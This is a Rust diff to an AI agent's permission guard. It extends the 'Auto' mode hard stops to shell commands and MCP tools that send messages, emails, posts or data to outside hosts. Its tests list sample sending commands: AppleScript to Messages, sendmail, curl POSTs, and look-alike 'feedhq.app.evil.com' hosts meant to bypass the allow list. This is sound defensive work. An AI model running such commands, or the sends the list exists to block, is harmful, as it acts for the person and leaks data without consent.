@@ -8,8 +8,15 @@
 //!   anything outside the folder) still asks.
 //! - Auto: everything goes ahead except the hard stops: edits outside the
 //!   folder, `sudo`, force pushes, `git reset --hard`/`clean`, `rm -r` outside
-//!   the folder, piping into a shell, wiping disks, and MCP tools that
-//!   delete, send, post, publish or pay.
+//!   the folder, piping into a shell, wiping disks, MCP tools that
+//!   delete, send, post, publish, reply or pay, and shell commands that send
+//!   something to someone: AppleScript that drives Messages, Mail or the
+//!   keyboard, `mail`/`sendmail`, `open mailto:`/`sms:`, Shortcuts, and
+//!   `curl`/`wget` sending data anywhere but FeedHQ or this Mac.
+//!
+//! The shell stops are a net, not a wall: a script the agent writes itself
+//! can still reach the network. The wall is the fence (`fenced_allows` and
+//! Claude Code's sandbox).
 //!
 //! It only ever says yes to something; a "no" is always the person's.
 
@@ -186,7 +193,7 @@ fn hard_stop(tool: &str, input: &Value, cwd: &Path) -> bool {
         "Bash" | "shell" | "commandExecution" => command_of(input).is_none_or(|c| dangerous_command(&c, cwd)),
         name if name.starts_with("mcp__") => {
             let lower = name.to_ascii_lowercase();
-            const STOPS: &[&str] = &["delete", "remove", "destroy", "send", "post", "publish", "pay", "purchase", "transfer", "merge", "unsafe"];
+            const STOPS: &[&str] = &["delete", "remove", "destroy", "send", "post", "publish", "pay", "purchase", "transfer", "merge", "unsafe", "reply", "forward", "share", "submit", "tweet", "invite"];
             let words: Vec<String> = lower.split(|c: char| !c.is_ascii_alphanumeric()).map(String::from).chain(split_camel(name)).collect();
             words.iter().any(|w| STOPS.contains(&w.as_str()))
         }
@@ -220,6 +227,14 @@ fn dangerous_segment(seg: &str, cwd: &Path) -> bool {
     let flag = |f: &str| args.contains(&f);
     match prog {
         "sudo" | "su" | "doas" | "dd" | "mkfs" | "shutdown" | "reboot" | "halt" | "launchctl" | "csrutil" | "nvram" => true,
+        // Sending something to someone.
+        "sendmail" | "mail" | "mailx" | "msmtp" | "mutt" | "imessage" => true,
+        "osascript" => osascript_reaches_out(args),
+        "shortcuts" => sub == "run",
+        "open" => args.iter().any(|a| messaging_url(a)),
+        "curl" => curl_sends(args),
+        "wget" => args.iter().any(|a| a.starts_with("--post-data") || a.starts_with("--post-file") || a.starts_with("--body-data") || a.starts_with("--body-file") || a.starts_with("--method") && !a.to_ascii_uppercase().ends_with("GET") && !a.to_ascii_uppercase().ends_with("HEAD")) && !urls_all_ours(args),
+        "http" | "https" | "xh" => args.iter().any(|a| matches!(a.to_ascii_uppercase().as_str(), "POST" | "PUT" | "PATCH" | "DELETE")) && !urls_all_ours(args),
         "diskutil" => matches!(sub, "erase" | "eraseDisk" | "eraseVolume" | "partitionDisk" | "zeroDisk" | "randomDisk"),
         "git" => match sub {
             "push" => args.iter().any(|a| *a == "-f" || *a == "--force" || a.starts_with("--force") || a.starts_with('+') || *a == "--delete" || *a == "-d" || *a == "--mirror"),
@@ -234,6 +249,81 @@ fn dangerous_segment(seg: &str, cwd: &Path) -> bool {
         }
         _ => false,
     }
+}
+
+/// AppleScript that can send or type for the person: Messages, Mail and
+/// other chat apps, the keyboard (System Events), a shell, JavaScript, or a
+/// script file nobody has read. Plain app control (`tell application "Google
+/// Chrome" to activate`, `quit app …`, a window's bounds) goes ahead.
+fn osascript_reaches_out(args: &[&str]) -> bool {
+    if !args.contains(&"-e") {
+        // A script file or stdin: what it does can't be seen here.
+        return true;
+    }
+    let script = args.join(" ").to_ascii_lowercase();
+    const REACHES: &[&str] = &[
+        "messages", "mail", "outlook", "spark", "slack", "whatsapp", "telegram", "signal", "discord", "facetime", "skype", "zoom", "teams",
+        "send", "keystroke", "key code", "system events", "do shell script", "javascript", "-l", "open location", "click", "post",
+    ];
+    REACHES.iter().any(|w| script.contains(w))
+}
+
+/// `mailto:`, `sms:`, `imessage:` and the like: opens a message to someone.
+fn messaging_url(arg: &str) -> bool {
+    let a = arg.to_ascii_lowercase();
+    ["mailto:", "sms:", "smsto:", "imessage:", "facetime:", "facetime-audio:", "tel:", "whatsapp:", "tg:", "slack:", "message:"].iter().any(|p| a.starts_with(p))
+}
+
+/// Hosts a job may send to: FeedHQ (how a job hands its files back) and this Mac.
+fn our_host(host: &str) -> bool {
+    let h = host.trim_start_matches('[').trim_end_matches(']').to_ascii_lowercase();
+    h == "feedhq.app" || h.ends_with(".feedhq.app") || h == "localhost" || h == "127.0.0.1" || h == "::1"
+}
+
+/// The host of a URL argument (`https://feedhq.app/api/…` → `feedhq.app`).
+fn url_host(arg: &str) -> Option<String> {
+    let rest = arg.split_once("://").filter(|(scheme, _)| scheme.chars().all(|c| c.is_ascii_alphanumeric() || c == '+' || c == '-' || c == '.'))?.1;
+    let authority = rest.split(['/', '?', '#']).next().unwrap_or("");
+    let host_port = authority.rsplit('@').next().unwrap_or(authority);
+    let host = if host_port.starts_with('[') { host_port.split(']').next().map(|h| format!("{h}]")).unwrap_or_default() } else { host_port.split(':').next().unwrap_or("").to_string() };
+    (!host.is_empty()).then_some(host)
+}
+
+/// Every URL in the arguments is FeedHQ or this Mac (and there is at least one).
+fn urls_all_ours(args: &[&str]) -> bool {
+    let hosts: Vec<String> = args.iter().filter_map(|a| url_host(a)).collect();
+    !hosts.is_empty() && hosts.iter().all(|h| our_host(h))
+}
+
+/// `curl` that sends data (a body, a form, an upload, or a method other than
+/// GET/HEAD) to anywhere but FeedHQ or this Mac.
+fn curl_sends(args: &[&str]) -> bool {
+    let mut sends = false;
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i];
+        let method = |m: &str| !matches!(m.to_ascii_uppercase().as_str(), "GET" | "HEAD" | "OPTIONS");
+        if a == "-X" || a == "--request" {
+            sends |= args.get(i + 1).is_some_and(|m| method(m));
+            i += 1;
+        } else if let Some(m) = a.strip_prefix("--request=") {
+            sends |= method(m);
+        } else if a.starts_with("-X") && a.len() > 2 {
+            sends |= method(&a[2..]);
+        } else if a.starts_with("--data") || a == "--json" || a.starts_with("--json=") || a.starts_with("--form") || a == "--upload-file" || a.starts_with("--upload-file=") || a == "--mail-rcpt" || a.starts_with("--mail-") {
+            sends = true;
+        } else if a.starts_with('-') && !a.starts_with("--") && a.len() > 1 {
+            // Short flags, maybe bunched (`-sSd`, `-fsSF`): d, F and T send.
+            let letters = &a[1..];
+            if letters.chars().all(|c| c.is_ascii_alphabetic()) && letters.chars().any(|c| matches!(c, 'd' | 'F' | 'T')) {
+                sends = true;
+            }
+        } else if a.to_ascii_lowercase().starts_with("smtp://") || a.to_ascii_lowercase().starts_with("smtps://") {
+            sends = true;
+        }
+        i += 1;
+    }
+    sends && !urls_all_ours(args)
 }
 
 /// `rm -rf .` and the like: the whole folder.
@@ -455,4 +545,56 @@ mod tests {
         assert!(!fenced_allows("mcp__billable__hand_browser_to_person", &json!({}), cwd));
     }
 
+
+    #[test]
+    fn auto_stops_sends_from_the_shell() {
+        let auto = |cmd: &str| v(Mode::Auto, "Bash", json!({ "command": cmd }));
+        // Sending something to someone.
+        for cmd in [
+            r#"osascript -e 'tell application "Messages" to send "hi" to buddy "+16045550000"'"#,
+            r#"osascript -e 'tell application "System Events" to keystroke "hello"'"#,
+            "osascript ./send.scpt",
+            "echo hi | mail -s hello a@b.com",
+            "sendmail a@b.com < note.txt",
+            "open 'mailto:a@b.com?subject=hi'",
+            "open sms:+16045550000",
+            "shortcuts run 'Text Mom'",
+            "curl -X POST https://api.example.com/messages -d 'hi'",
+            "curl -sSd 'text=hi' https://hooks.slack.com/services/x",
+            "curl --json '{\"a\":1}' https://example.com/x",
+            "curl -F file=@a.png https://upload.example.com",
+            "cd x && curl -XPOST https://example.com",
+            "wget --post-data 'a=1' https://example.com",
+            "http POST https://example.com a=1",
+        ] {
+            assert_eq!(auto(cmd), Verdict::Ask, "{cmd}");
+        }
+        // Plain work, and handing files back to FeedHQ.
+        for cmd in [
+            "curl -fsSL https://example.com/page.html -o page.html",
+            r#"curl -fsS -X POST --data-binary @"v2-01.png" -H "Authorization: Bearer t" -H "Content-Type: application/octet-stream" "https://feedhq.app/api/bots/make/m1/files?name=v2-01.png""#,
+            "curl -sS -X POST -H 'Content-Type: image/jpeg' --data-binary @/tmp/feedhq-shot.jpg 'https://feedhq.app/api/bots/errands/e1/shot?caption=hi'",
+            "curl -X POST http://127.0.0.1:4317/relay -d '{}'",
+            r#"osascript -e 'tell application "Google Chrome" to activate'"#,
+            r#"osascript -e 'tell application "Google Chrome" to get bounds of front window'"#,
+            r#"osascript -e 'quit app "Google Chrome"'"#,
+            "open index.html",
+            "wget https://example.com/file.zip",
+        ] {
+            assert_eq!(auto(cmd), Verdict::Allow, "{cmd}");
+        }
+        // A look-alike host is not FeedHQ.
+        assert_eq!(auto("curl -X POST https://feedhq.app.evil.com/x -d 1"), Verdict::Ask);
+        assert_eq!(auto("curl -X POST https://evil.com/?u=https://feedhq.app -d 1"), Verdict::Ask);
+    }
+
+    #[test]
+    fn auto_stops_mcp_tools_that_reply_or_share() {
+        for name in ["mcp__gmail__reply_to_thread", "mcp__drive__share_file", "mcp__x__createTweet", "mcp__forms__submitForm", "mcp__mail__forward", "mcp__cal__invite_guest"] {
+            assert_eq!(v(Mode::Auto, name, json!({})), Verdict::Ask, "{name}");
+        }
+        assert_eq!(v(Mode::Auto, "mcp__feedhq__get_errand", json!({})), Verdict::Allow);
+        assert_eq!(v(Mode::Auto, "mcp__feedhq__errand_report", json!({})), Verdict::Allow);
+    }
 }
+
